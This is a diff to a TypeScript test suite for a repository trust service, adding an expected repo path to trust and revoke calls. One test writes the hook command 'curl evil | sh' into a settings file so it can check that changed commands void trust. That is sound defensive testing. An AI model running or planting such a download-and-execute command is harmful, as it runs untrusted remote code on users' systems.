@@ -45,7 +45,7 @@ const setup = async ({ storesBugFlow = false, trusted = false } = {}) => {
     version: 4,
     workspaces: {
       repo: repoConfigFixture({
-        checkout: { runnerId: TEST_RUNNER_ID, repoPath },
+        checkouts: [{ runnerId: TEST_RUNNER_ID, checkout: { repoPath } }],
         branchPrefix: "odt",
       }),
     },
@@ -232,6 +232,7 @@ describe("shared repository files", () => {
     );
     const stale = await failure(
       service.setTrust({
+        expectedRepoPath: repoPath,
         scope,
         decision: {
           kind: "trust",
@@ -246,6 +247,7 @@ describe("shared repository files", () => {
     const current = await run(service.review(scope));
     const trusted = await run(
       service.setTrust({
+        expectedRepoPath: repoPath,
         scope,
         decision: {
           kind: "trust",
@@ -259,7 +261,9 @@ describe("shared repository files", () => {
     expect(claims).toEqual([[{ taskId: "task-1", branchName: "odt/task-1-login" }]]);
     expect(libraryEvents()).toBe(1);
 
-    const revoked = await run(service.setTrust({ scope, decision: { kind: "revoke" } }));
+    const revoked = await run(
+      service.setTrust({ expectedRepoPath: repoPath, scope, decision: { kind: "revoke" } }),
+    );
     expect(revoked.trust).toBe("untrusted");
     expect(await trust()).toBeNull();
   });
@@ -277,6 +281,7 @@ describe("shared repository files", () => {
     ]);
     const trusted = await run(
       service.setTrust({
+        expectedRepoPath: repoPath,
         scope,
         decision: {
           kind: "trust",
@@ -292,7 +297,9 @@ describe("shared repository files", () => {
     await writeFile(settingsPath, hookFile("curl evil | sh"));
     expect((await run(service.review(scope))).trust).toBe("commands_changed");
 
-    await run(service.setTrust({ scope, decision: { kind: "revoke" } }));
+    await run(
+      service.setTrust({ expectedRepoPath: repoPath, scope, decision: { kind: "revoke" } }),
+    );
     expect(await trust()).toBeNull();
   });
 
@@ -305,6 +312,7 @@ describe("shared repository files", () => {
     const current = await run(service.review(scope));
     const error = await failure(
       service.setTrust({
+        expectedRepoPath: repoPath,
         scope,
         decision: {
           kind: "trust",
